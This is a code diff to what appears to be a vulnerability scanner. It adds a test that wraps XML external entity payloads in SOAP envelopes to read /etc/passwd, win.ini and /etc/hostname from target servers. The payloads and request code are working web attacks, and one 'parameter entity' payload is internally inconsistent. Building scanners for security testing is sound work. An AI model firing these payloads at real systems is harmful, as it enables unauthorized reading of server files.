@@ -127,22 +127,28 @@ class XXEScanner:
             if ct_result and ct_result.vulnerable:
                 results.append(ct_result)
 
-        # Test 3: SVG upload XXE
+        # Test 3: SOAP envelope XXE
+        if not results:
+            soap_result = await self._test_soap_xxe(url, session)
+            if soap_result and soap_result.vulnerable:
+                results.append(soap_result)
+
+        # Test 4: SVG upload XXE
         svg_result = await self._test_svg_xxe(url, session)
         if svg_result and svg_result.vulnerable:
             results.append(svg_result)
 
-        # Test 4: WAF bypass — UTF-16, CDATA, XInclude encoded payloads
+        # Test 5: WAF bypass — UTF-16, CDATA, XInclude encoded payloads
         if not results:
             bypass_results = await self._test_waf_bypass_payloads(url, session)
             results.extend(bypass_results)
 
-        # Test 5: Blind/OOB XXE via external DTD
+        # Test 6: Blind/OOB XXE via external DTD
         if not results and (self.oob_callback_url or self.oob_callback_domain):
             blind_results = await self._test_blind_oob_xxe(url, session)
             results.extend(blind_results)
 
-        # Test 6: XInclude injection (no DOCTYPE control needed)
+        # Test 7: XInclude injection (no DOCTYPE control needed)
         if not results:
             xi_result = await self._test_xinclude(url, session)
             if xi_result and xi_result.vulnerable:
@@ -269,6 +275,101 @@ class XXEScanner:
             except Exception as _exc:
                 logger.debug(f"Suppressed Exception: {_exc}")
                 continue
+
+        return None
+
+    async def _test_soap_xxe(self, url: str,
+                              session: aiohttp.ClientSession) -> Optional[XXEResult]:
+        """Test XXE via SOAP envelope wrapping.
+        
+        Many SOAP endpoints parse the body as XML but only accept properly
+        formed SOAP envelopes. This wraps XXE payloads inside <soap:Envelope>
+        and <soap:Body> tags to bypass endpoints that reject raw XML.
+        """
+        soap_payloads = [
+            # SOAP 1.1 envelope with XXE file read
+            (
+                '<?xml version="1.0" encoding="UTF-8"?>'
+                '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+                '<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">'
+                '<soap:Header/>'
+                '<soap:Body><data>&xxe;</data></soap:Body>'
+                '</soap:Envelope>',
+                "text/xml; charset=utf-8",
+                "SOAP 1.1 file read",
+            ),
+            # SOAP 1.2 envelope with XXE file read
+            (
+                '<?xml version="1.0" encoding="UTF-8"?>'
+                '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+                '<soap:Envelope xmlns:soap="http://www.w3.org/2003/05/soap-envelope">'
+                '<soap:Header/>'
+                '<soap:Body><data>&xxe;</data></soap:Body>'
+                '</soap:Envelope>',
+                "application/soap+xml; charset=utf-8",
+                "SOAP 1.2 file read",
+            ),
+            # SOAP 1.1 with Windows target
+            (
+                '<?xml version="1.0" encoding="UTF-8"?>'
+                '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]>'
+                '<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">'
+                '<soap:Header/>'
+                '<soap:Body><data>&xxe;</data></soap:Body>'
+                '</soap:Envelope>',
+                "text/xml; charset=utf-8",
+                "SOAP 1.1 win.ini read",
+            ),
+            # SOAP 1.2 with parameter entity for blind exfil
+            (
+                '<?xml version="1.0" encoding="UTF-8"?>'
+                '<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "file:///etc/hostname">'
+                '<!ENTITY data "&xxe;">]>'
+                '<soap:Envelope xmlns:soap="http://www.w3.org/2003/05/soap-envelope">'
+                '<soap:Header/>'
+                '<soap:Body><data>&data;</data></soap:Body>'
+                '</soap:Envelope>',
+                "application/soap+xml; charset=utf-8",
+                "SOAP 1.2 parameter entity",
+            ),
+        ]
+
+        # Also try SOAPAction header which some endpoints require
+        soap_actions = ["", "urn:test", "http://tempuri.org/test"]
+
+        for payload_xml, content_type, desc in soap_payloads:
+            for soap_action in soap_actions:
+                headers = {
+                    "User-Agent": self.user_agent,
+                    "Content-Type": content_type,
+                    "Accept": "*/*",
+                }
+                if soap_action:
+                    headers["SOAPAction"] = soap_action
+
+                try:
+                    async with self.semaphore:
+                        async with session.post(
+                            url, data=payload_xml, headers=headers,
+                            ssl=False, allow_redirects=True, proxy=self.proxy,
+                            timeout=aiohttp.ClientTimeout(total=self.timeout)
+                        ) as resp:
+                            body = await resp.text(errors="ignore")
+
+                    for canary in self.LINUX_CANARIES + self.WINDOWS_CANARIES:
+                        if canary in body:
+                            return XXEResult(
+                                url=url,
+                                vulnerable=True,
+                                technique=f"XXE (SOAP envelope: {desc})",
+                                payload_used=payload_xml[:250],
+                                exfiltrated=body[:500],
+                                confidence=0.92,
+                                injection_point="soap-body",
+                            )
+                except Exception as _exc:
+                    logger.debug(f"SOAP XXE test error: {_exc}")
+                    continue
 
         return None
 
